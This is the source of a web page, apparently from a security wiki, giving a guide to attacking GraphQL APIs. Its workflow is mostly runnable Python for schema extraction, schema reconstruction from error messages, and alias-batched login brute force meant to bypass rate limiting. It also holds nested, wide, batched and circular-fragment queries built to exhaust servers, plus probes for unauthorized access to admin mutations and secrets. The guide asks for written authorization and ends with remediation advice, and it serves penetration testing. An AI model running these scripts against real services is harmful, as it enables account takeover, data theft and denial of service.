@@ -1,0 +1,541 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing GraphQL Introspection Attack | risks.dev</title>
+<meta name="description" content="Performs GraphQL introspection attacks that extract the full API schema (types, queries, mutations, subscriptions, field definitions), map the attack...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-graphql-introspection-attack">
+<meta property="og:title" content="Performing GraphQL Introspection Attack | risks.dev">
+<meta property="og:description" content="Performs GraphQL introspection attacks that extract the full API schema (types, queries, mutations, subscriptions, field definitions), map the attack...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-graphql-introspection-attack">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/api-security">API security</a></nav>
+<h1>Performing GraphQL Introspection Attack</h1>
+<p class="lead">Performs GraphQL introspection attacks that extract the full API schema (types, queries, mutations, subscriptions, field definitions), map the attack surface, test query depth/complexity limits, and exploit GraphQL-specific weaknesses such as batching attacks, alias-based brute force, and nested query DoS. Use for GraphQL security testing, schema enumeration, or GraphQL API penetration testing.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Testing GraphQL endpoints for exposed introspection that reveals the complete API schema</li>
+<li>Mapping the attack surface of a GraphQL API to identify sensitive queries, mutations, and types</li>
+<li>Testing for GraphQL-specific vulnerabilities including query depth abuse, batching attacks, and field-level authorization</li>
+<li>Assessing GraphQL implementations where introspection is disabled but schema can be reconstructed through error messages</li>
+<li>Evaluating defenses against resource exhaustion through deeply nested or complex GraphQL queries</li>
+</ul>
+<p><strong>Do not use</strong> without written authorization. Schema extraction and query abuse testing can impact service availability.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization specifying the GraphQL endpoint and testing scope</li>
+<li>Burp Suite Professional with InQL extension (v6.1+) for automated schema analysis</li>
+<li>Python 3.10+ with <code>requests</code> and <code>gql</code> libraries</li>
+<li>GraphQL Voyager or GraphQL Playground for schema visualization</li>
+<li>Clairvoyance tool for schema reconstruction when introspection is disabled</li>
+<li>Wordlists for GraphQL field and type name brute-forcing</li>
+</ul>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-graphql-endpoint-discovery">Step 1: GraphQL Endpoint Discovery</h3>
+<pre tabindex="0"><code>import requests
+import json
+
+TARGET = &quot;https://target-api.example.com&quot;
+headers = {&quot;Content-Type&quot;: &quot;application/json&quot;}
+
+# Common GraphQL endpoint paths
+GRAPHQL_PATHS = [
+    &quot;/graphql&quot;, &quot;/graphql/&quot;, &quot;/gql&quot;, &quot;/query&quot;,
+    &quot;/api/graphql&quot;, &quot;/api/gql&quot;, &quot;/api/v1/graphql&quot;,
+    &quot;/v1/graphql&quot;, &quot;/v2/graphql&quot;,
+    &quot;/graphql/console&quot;, &quot;/graphql/playground&quot;,
+    &quot;/graphiql&quot;, &quot;/altair&quot;, &quot;/explorer&quot;,
+    &quot;/graph&quot;, &quot;/api/graph&quot;,
+]
+
+# Probe for GraphQL endpoints
+for path in GRAPHQL_PATHS:
+    # Test with a simple introspection query
+    query = {&quot;query&quot;: &quot;{ __typename }&quot;}
+    try:
+        resp = requests.post(f&quot;{TARGET}{path}&quot;, headers=headers, json=query, timeout=5)
+        if resp.status_code == 200 and (&quot;data&quot; in resp.text or &quot;__typename&quot; in resp.text):
+            print(f&quot;[FOUND] GraphQL endpoint: {TARGET}{path}&quot;)
+            print(f&quot;  Response: {resp.text[:200]}&quot;)
+    except requests.exceptions.RequestException:
+        pass
+
+    # Also test GET method
+    try:
+        resp = requests.get(f&quot;{TARGET}{path}?query={{__typename}}&quot;, timeout=5)
+        if resp.status_code == 200 and (&quot;data&quot; in resp.text or &quot;__typename&quot; in resp.text):
+            print(f&quot;[FOUND] GraphQL endpoint (GET): {TARGET}{path}&quot;)
+    except requests.exceptions.RequestException:
+        pass</code></pre>
+<h3 id="s-step-2-full-introspection-query">Step 2: Full Introspection Query</h3>
+<pre tabindex="0"><code>GRAPHQL_URL = f&quot;{TARGET}/graphql&quot;
+auth_headers = {**headers, &quot;Authorization&quot;: &quot;Bearer &lt;token&gt;&quot;}
+
+# Full introspection query to extract complete schema
+FULL_INTROSPECTION = {
+    &quot;query&quot;: &quot;&quot;&quot;
+    query IntrospectionQuery {
+      __schema {
+        queryType { name }
+        mutationType { name }
+        subscriptionType { name }
+        types {
+          ...FullType
+        }
+        directives {
+          name
+          description
+          locations
+          args {
+            ...InputValue
+          }
+        }
+      }
+    }
+
+    fragment FullType on __Type {
+      kind
+      name
+      description
+      fields(includeDeprecated: true) {
+        name
+        description
+        args {
+          ...InputValue
+        }
+        type {
+          ...TypeRef
+        }
+        isDeprecated
+        deprecationReason
+      }
+      inputFields {
+        ...InputValue
+      }
+      interfaces {
+        ...TypeRef
+      }
+      enumValues(includeDeprecated: true) {
+        name
+        description
+        isDeprecated
+        deprecationReason
+      }
+      possibleTypes {
+        ...TypeRef
+      }
+    }
+
+    fragment InputValue on __InputValue {
+      name
+      description
+      type { ...TypeRef }
+      defaultValue
+    }
+
+    fragment TypeRef on __Type {
+      kind
+      name
+      ofType {
+        kind
+        name
+        ofType {
+          kind
+          name
+          ofType {
+            kind
+            name
+            ofType {
+              kind
+              name
+            }
+          }
+        }
+      }
+    }
+    &quot;&quot;&quot;
+}
+
+resp = requests.post(GRAPHQL_URL, headers=auth_headers, json=FULL_INTROSPECTION)
+
+if resp.status_code == 200:
+    schema = resp.json()
+    if &quot;data&quot; in schema and &quot;__schema&quot; in schema[&quot;data&quot;]:
+        print(&quot;[VULNERABLE] Full introspection enabled&quot;)
+        types = schema[&quot;data&quot;][&quot;__schema&quot;][&quot;types&quot;]
+
+        # Categorize types
+        custom_types = [t for t in types if not t[&quot;name&quot;].startswith(&quot;__&quot;)]
+        queries = schema[&quot;data&quot;][&quot;__schema&quot;][&quot;queryType&quot;]
+        mutations = schema[&quot;data&quot;][&quot;__schema&quot;].get(&quot;mutationType&quot;)
+
+        print(f&quot;\nSchema Summary:&quot;)
+        print(f&quot;  Custom Types: {len(custom_types)}&quot;)
+        print(f&quot;  Query Type: {queries['name'] if queries else 'None'}&quot;)
+        print(f&quot;  Mutation Type: {mutations['name'] if mutations else 'None'}&quot;)
+
+        # List all custom types and their fields
+        for t in custom_types:
+            if t.get(&quot;fields&quot;):
+                print(f&quot;\n  Type: {t['name']}&quot;)
+                for field in t[&quot;fields&quot;]:
+                    field_type = field[&quot;type&quot;][&quot;name&quot;] or field[&quot;type&quot;].get(&quot;ofType&quot;, {}).get(&quot;name&quot;, &quot;&quot;)
+                    print(f&quot;    - {field['name']}: {field_type}&quot;)
+
+        # Save schema for further analysis
+        with open(&quot;graphql_schema.json&quot;, &quot;w&quot;) as f:
+            json.dump(schema, f, indent=2)
+        print(&quot;\nSchema saved to graphql_schema.json&quot;)
+    else:
+        print(&quot;[SECURED] Introspection disabled or restricted&quot;)
+        print(f&quot;Response: {resp.text[:500]}&quot;)
+else:
+    print(f&quot;Request failed: {resp.status_code}&quot;)</code></pre>
+<h3 id="s-step-3-sensitive-data-identification-in-schema">Step 3: Sensitive Data Identification in Schema</h3>
+<pre tabindex="0"><code># Analyze the extracted schema for sensitive fields and types
+SENSITIVE_INDICATORS = {
+    &quot;field_names&quot;: [
+        &quot;password&quot;, &quot;passwordHash&quot;, &quot;secret&quot;, &quot;token&quot;, &quot;apiKey&quot;, &quot;ssn&quot;,
+        &quot;socialSecurity&quot;, &quot;creditCard&quot;, &quot;cardNumber&quot;, &quot;cvv&quot;, &quot;pin&quot;,
+        &quot;privateKey&quot;, &quot;internalId&quot;, &quot;salary&quot;, &quot;bankAccount&quot;, &quot;taxId&quot;,
+        &quot;mfaSecret&quot;, &quot;refreshToken&quot;, &quot;sessionId&quot;, &quot;debugInfo&quot;
+    ],
+    &quot;type_names&quot;: [
+        &quot;Admin&quot;, &quot;Internal&quot;, &quot;Debug&quot;, &quot;Secret&quot;, &quot;Private&quot;,
+        &quot;SystemConfig&quot;, &quot;AuditLog&quot;, &quot;PaymentInfo&quot;, &quot;Credential&quot;
+    ],
+    &quot;mutation_names&quot;: [
+        &quot;deleteUser&quot;, &quot;resetPassword&quot;, &quot;changeRole&quot;, &quot;elevatePrivilege&quot;,
+        &quot;createAdmin&quot;, &quot;disableMFA&quot;, &quot;exportData&quot;, &quot;deleteAuditLog&quot;,
+        &quot;updateConfig&quot;, &quot;runMigration&quot;, &quot;executeQuery&quot;
+    ]
+}
+
+if &quot;data&quot; in schema:
+    print(&quot;\n=== Sensitive Schema Analysis ===\n&quot;)
+
+    for t in custom_types:
+        # Check type names
+        for sensitive_type in SENSITIVE_INDICATORS[&quot;type_names&quot;]:
+            if sensitive_type.lower() in t[&quot;name&quot;].lower():
+                print(f&quot;[SENSITIVE TYPE] {t['name']}&quot;)
+
+        # Check field names
+        if t.get(&quot;fields&quot;):
+            for field in t[&quot;fields&quot;]:
+                for sensitive_field in SENSITIVE_INDICATORS[&quot;field_names&quot;]:
+                    if sensitive_field.lower() in field[&quot;name&quot;].lower():
+                        print(f&quot;[SENSITIVE FIELD] {t['name']}.{field['name']}&quot;)
+
+    # Check mutation names
+    if mutations:
+        mutation_type = next((t for t in types if t[&quot;name&quot;] == mutations[&quot;name&quot;]), None)
+        if mutation_type and mutation_type.get(&quot;fields&quot;):
+            for mutation in mutation_type[&quot;fields&quot;]:
+                for sensitive_mut in SENSITIVE_INDICATORS[&quot;mutation_names&quot;]:
+                    if sensitive_mut.lower() in mutation[&quot;name&quot;].lower():
+                        print(f&quot;[SENSITIVE MUTATION] {mutation['name']}&quot;)</code></pre>
+<h3 id="s-step-4-schema-reconstruction-when-introspection-is-disabled">Step 4: Schema Reconstruction When Introspection is Disabled</h3>
+<pre tabindex="0"><code># Use field suggestion errors to reconstruct the schema
+def bruteforce_field(type_name, field_wordlist):
+    &quot;&quot;&quot;Use GraphQL error messages to discover valid fields.&quot;&quot;&quot;
+    discovered_fields = []
+
+    for field_name in field_wordlist:
+        query = {&quot;query&quot;: f&quot;{{ {type_name} {{ {field_name} }} }}&quot;}
+        resp = requests.post(GRAPHQL_URL, headers=auth_headers, json=query)
+        response_text = resp.text.lower()
+
+        # GraphQL often suggests valid field names in error messages
+        if &quot;did you mean&quot; in response_text:
+            # Extract suggestions
+            import re
+            suggestions = re.findall(r'&quot;(\w+)&quot;', resp.text)
+            for s in suggestions:
+                if s not in discovered_fields:
+                    discovered_fields.append(s)
+                    print(f&quot;  [DISCOVERED] {type_name}.{s} (via suggestion)&quot;)
+
+        elif resp.status_code == 200 and &quot;errors&quot; not in resp.json():
+            discovered_fields.append(field_name)
+            print(f&quot;  [VALID] {type_name}.{field_name}&quot;)
+
+    return discovered_fields
+
+# Common GraphQL field names wordlist
+FIELD_WORDLIST = [
+    &quot;id&quot;, &quot;name&quot;, &quot;email&quot;, &quot;username&quot;, &quot;password&quot;, &quot;role&quot;, &quot;token&quot;,
+    &quot;createdAt&quot;, &quot;updatedAt&quot;, &quot;status&quot;, &quot;type&quot;, &quot;description&quot;, &quot;title&quot;,
+    &quot;firstName&quot;, &quot;lastName&quot;, &quot;phone&quot;, &quot;address&quot;, &quot;avatar&quot;, &quot;bio&quot;,
+    &quot;isAdmin&quot;, &quot;isActive&quot;, &quot;permissions&quot;, &quot;groups&quot;, &quot;orders&quot;, &quot;items&quot;,
+    &quot;price&quot;, &quot;quantity&quot;, &quot;total&quot;, &quot;currency&quot;, &quot;paymentMethod&quot;,
+    &quot;ssn&quot;, &quot;dateOfBirth&quot;, &quot;creditCard&quot;, &quot;bankAccount&quot;, &quot;salary&quot;,
+    &quot;apiKey&quot;, &quot;secretKey&quot;, &quot;refreshToken&quot;, &quot;mfaEnabled&quot;, &quot;lastLogin&quot;,
+]
+
+# Try to discover fields on common type names
+for type_name in [&quot;user&quot;, &quot;users&quot;, &quot;me&quot;, &quot;currentUser&quot;, &quot;admin&quot;, &quot;order&quot;, &quot;account&quot;]:
+    print(f&quot;\nBrute-forcing fields on '{type_name}':&quot;)
+    fields = bruteforce_field(type_name, FIELD_WORDLIST)</code></pre>
+<h3 id="s-step-5-graphql-attack-techniques">Step 5: GraphQL Attack Techniques</h3>
+<pre tabindex="0"><code># Attack 1: Alias-based batching for brute force (bypasses rate limiting)
+def alias_brute_force_login(usernames, password=&quot;Password123&quot;):
+    &quot;&quot;&quot;Use GraphQL aliases to send multiple login attempts in one request.&quot;&quot;&quot;
+    aliases = []
+    for i, username in enumerate(usernames[:100]):  # Max 100 per batch
+        aliases.append(f&quot;&quot;&quot;
+        attempt_{i}: login(username: &quot;{username}&quot;, password: &quot;{password}&quot;) {{
+            token
+            user {{ id email }}
+        }}
+        &quot;&quot;&quot;)
+
+    query = {&quot;query&quot;: &quot;mutation { &quot; + &quot; &quot;.join(aliases) + &quot; }&quot;}
+    resp = requests.post(GRAPHQL_URL, headers=headers, json=query)
+    if resp.status_code == 200:
+        data = resp.json().get(&quot;data&quot;, {})
+        for key, value in data.items():
+            if value and value.get(&quot;token&quot;):
+                print(f&quot;[SUCCESS] {key}: token obtained&quot;)
+    return resp
+
+# Attack 2: Query depth attack (DoS)
+def generate_deep_query(depth=50):
+    &quot;&quot;&quot;Generate a deeply nested query to test depth limits.&quot;&quot;&quot;
+    query = &quot;{ users { friends &quot; * depth
+    query += &quot;{ id name }&quot; + &quot; } &quot; * depth + &quot; }&quot;
+    return {&quot;query&quot;: query}
+
+deep_query = generate_deep_query(20)
+resp = requests.post(GRAPHQL_URL, headers=auth_headers, json=deep_query)
+print(f&quot;Depth 20 query: {resp.status_code}&quot;)
+if resp.status_code == 200 and &quot;errors&quot; not in resp.json():
+    print(&quot;[VULNERABLE] No query depth limit enforced&quot;)
+
+# Attack 3: Field duplication attack (resource exhaustion)
+def generate_wide_query(width=1000):
+    &quot;&quot;&quot;Repeat expensive fields many times using aliases.&quot;&quot;&quot;
+    fields = &quot; &quot;.join([f&quot;field_{i}: users {{ id email name role }}&quot; for i in range(width)])
+    return {&quot;query&quot;: &quot;{ &quot; + fields + &quot; }&quot;}
+
+wide_query = generate_wide_query(500)
+resp = requests.post(GRAPHQL_URL, headers=auth_headers, json=wide_query)
+print(f&quot;Width 500 query: {resp.status_code}&quot;)
+
+# Attack 4: Batched queries
+batch_queries = [
+    {&quot;query&quot;: &quot;{ users { id email } }&quot;},
+    {&quot;query&quot;: &quot;{ orders { id total } }&quot;},
+    {&quot;query&quot;: &quot;{ admin { settings } }&quot;},
+] * 100  # 300 queries in one request
+
+resp = requests.post(GRAPHQL_URL, headers=auth_headers, json=batch_queries)
+print(f&quot;Batch 300 queries: {resp.status_code}&quot;)
+
+# Attack 5: Circular fragment (DoS)
+circular_query = {
+    &quot;query&quot;: &quot;&quot;&quot;
+    query {
+      users {
+        ...UserFields
+      }
+    }
+    fragment UserFields on User {
+      friends {
+        ...UserFields
+      }
+    }
+    &quot;&quot;&quot;
+}
+resp = requests.post(GRAPHQL_URL, headers=auth_headers, json=circular_query)
+print(f&quot;Circular fragment: {resp.status_code}&quot;)</code></pre>
+<h3 id="s-step-6-field-level-authorization-testing">Step 6: Field-Level Authorization Testing</h3>
+<pre tabindex="0"><code># Test if different user roles can access the same fields
+user_token = &quot;Bearer &lt;regular_user_token&gt;&quot;
+admin_token_val = &quot;Bearer &lt;admin_token&gt;&quot;
+
+# Query sensitive fields as regular user
+sensitive_queries = [
+    {
+        &quot;name&quot;: &quot;User PII fields&quot;,
+        &quot;query&quot;: '{ users { id email ssn dateOfBirth salary internalNotes } }'
+    },
+    {
+        &quot;name&quot;: &quot;Admin mutations&quot;,
+        &quot;query&quot;: 'mutation { deleteUser(id: &quot;1002&quot;) { success } }'
+    },
+    {
+        &quot;name&quot;: &quot;System config&quot;,
+        &quot;query&quot;: '{ systemConfig { databaseUrl secretKey apiKeys } }'
+    },
+    {
+        &quot;name&quot;: &quot;Audit logs&quot;,
+        &quot;query&quot;: '{ auditLogs { action userId ipAddress timestamp } }'
+    },
+]
+
+for sq in sensitive_queries:
+    # Test as regular user
+    resp_user = requests.post(GRAPHQL_URL,
+        headers={**headers, &quot;Authorization&quot;: user_token},
+        json={&quot;query&quot;: sq[&quot;query&quot;]})
+
+    # Test as admin
+    resp_admin = requests.post(GRAPHQL_URL,
+        headers={**headers, &quot;Authorization&quot;: admin_token_val},
+        json={&quot;query&quot;: sq[&quot;query&quot;]})
+
+    user_ok = resp_user.status_code == 200 and &quot;errors&quot; not in resp_user.json()
+    admin_ok = resp_admin.status_code == 200 and &quot;errors&quot; not in resp_admin.json()
+
+    if user_ok and admin_ok:
+        print(f&quot;[BFLA] {sq['name']}: Both user and admin can access&quot;)
+    elif user_ok and not admin_ok:
+        print(f&quot;[ANOMALY] {sq['name']}: User can access but admin cannot&quot;)
+    elif not user_ok and admin_ok:
+        print(f&quot;[SECURE] {sq['name']}: Only admin can access&quot;)
+    else:
+        print(f&quot;[BLOCKED] {sq['name']}: Neither can access&quot;)</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>GraphQL Introspection</strong></td>
+<td>Built-in capability to query the schema definition, exposing all types, fields, queries, mutations, and subscriptions available in the API</td>
+</tr>
+<tr>
+<td><strong>Query Depth Attack</strong></td>
+<td>Sending deeply nested queries that cause exponential resolver execution, consuming server resources and potentially causing DoS</td>
+</tr>
+<tr>
+<td><strong>Alias-Based Batching</strong></td>
+<td>Using GraphQL aliases to execute multiple operations in a single request, bypassing per-request rate limiting</td>
+</tr>
+<tr>
+<td><strong>Schema Reconstruction</strong></td>
+<td>Reconstructing the GraphQL schema when introspection is disabled by analyzing error messages and field suggestions</td>
+</tr>
+<tr>
+<td><strong>Field-Level Authorization</strong></td>
+<td>Controlling access to individual fields within a GraphQL type based on the authenticated user&#39;s role or permissions</td>
+</tr>
+<tr>
+<td><strong>Query Complexity Analysis</strong></td>
+<td>Calculating the computational cost of a GraphQL query before execution to enforce resource limits</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>InQL (Burp Suite Extension)</strong>: Automated GraphQL introspection, schema analysis, and attack generation with support for schema brute-forcing</li>
+<li><strong>Clairvoyance</strong>: Schema reconstruction tool that works even when introspection is disabled, using error-based field discovery</li>
+<li><strong>GraphQL Voyager</strong>: Visual schema explorer that generates interactive diagrams from introspection results</li>
+<li><strong>Altair GraphQL Client</strong>: Feature-rich GraphQL IDE for crafting and testing queries with authentication support</li>
+<li><strong>graphql-cop</strong>: GraphQL security auditor that tests for common misconfigurations including introspection, field suggestions, and query limits</li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-e-commerce-graphql-api-security-assessment">Scenario: E-Commerce GraphQL API Security Assessment</h3>
+<p><strong>Context</strong>: An e-commerce platform migrated from REST to GraphQL. The GraphQL endpoint serves the web and mobile frontends. Introspection was left enabled during development and was not disabled for production.</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Run full introspection query against <code>/graphql</code> endpoint - complete schema extracted with 45 types, 120 queries, and 38 mutations</li>
+<li>Identify sensitive types: <code>AdminUser</code>, <code>PaymentInfo</code>, <code>InternalConfig</code>, <code>AuditLog</code></li>
+<li>Discover that <code>User</code> type exposes <code>passwordHash</code>, <code>mfaSecret</code>, and <code>lastLoginIp</code> fields</li>
+<li>Find admin mutations accessible to regular users: <code>deleteUser</code>, <code>updateRole</code>, <code>exportAllOrders</code></li>
+<li>Test query depth: no limit enforced, nested query 50 levels deep executes successfully and takes 45 seconds</li>
+<li>Test alias batching: 1000 login attempts in a single request bypass rate limiting</li>
+<li>Test batch queries: array of 500 queries accepted without limit</li>
+<li>Schema reveals internal <code>InternalConfig</code> type with <code>databaseConnectionString</code> and <code>stripeSecretKey</code> fields</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Assuming introspection is the only way to discover the schema (error messages and field suggestions reveal information even when introspection is disabled)</li>
+<li>Not testing mutations which often have weaker authorization than queries</li>
+<li>Missing subscription endpoints that may expose real-time data streams without authentication</li>
+<li>Not testing query complexity limits with realistic payloads that trigger expensive database operations</li>
+<li>Ignoring that GraphQL over WebSocket (subscriptions) may have different authentication requirements</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Finding: GraphQL Introspection Enabled with Sensitive Schema Exposure
+
+**ID**: API-GQL-001
+**Severity**: High (CVSS 7.5)
+**Affected Endpoint**: POST /graphql
+**Tools Used**: InQL, Clairvoyance, custom Python scripts
+
+**Description**:
+The GraphQL endpoint has introspection enabled in production, exposing
+the complete API schema including 45 types, 120 queries, and 38 mutations.
+The schema reveals sensitive internal types (AdminUser, PaymentInfo,
+InternalConfig) and exposes fields containing password hashes, MFA secrets,
+and database connection strings. No query depth or complexity limits are
+enforced, enabling denial-of-service through nested queries.
+
+**Schema Highlights**:
+- User.passwordHash: bcrypt hash exposed
+- User.mfaSecret: TOTP secret exposed (allows MFA bypass)
+- InternalConfig.databaseConnectionString: Production DB credentials
+- InternalConfig.stripeSecretKey: Payment processing API key
+- 12 admin mutations accessible to regular users
+
+**Impact**:
+An attacker can extract the complete API schema, identify sensitive
+fields, access password hashes and MFA secrets for any user, retrieve
+production database credentials, and execute admin-only mutations.
+
+**Remediation**:
+1. Disable introspection in production: set introspection to false in the GraphQL server config
+2. Implement field-level authorization using GraphQL directives (@auth, @hasRole)
+3. Remove sensitive fields from the schema or restrict them with authorization middleware
+4. Implement query depth limiting (max 10 levels) and complexity scoring
+5. Disable field suggestions in error messages to prevent schema reconstruction
+6. Rate limit GraphQL requests per query, not just per HTTP request</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/api-security">API security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-graphql-introspection-attack</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1552.001, T1110</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-inql-burp-suite-extension">InQL (Burp Suite Extension)</a>, <a href="/wiki/security-tools#t-clairvoyance">Clairvoyance</a>, <a href="/wiki/security-tools#t-graphql-voyager">GraphQL Voyager</a>, <a href="/wiki/security-tools#t-altair-graphql-client">Altair GraphQL Client</a>, <a href="/wiki/security-tools#t-graphql-cop">graphql-cop</a></li>
+<li><a href="/skills/performing-graphql-introspection-attack/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/performing-graphql-security-assessment">Performing GraphQL Security Assessment</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-graphql-depth-limit-attack">Performing GraphQL Depth Limit Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/conducting-api-security-testing">Conducting API Security Testing</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-api-security-with-owasp-top-10">Testing API Security with OWASP Top 10</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/detecting-api-enumeration-attacks">Detecting API Enumeration Attacks</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
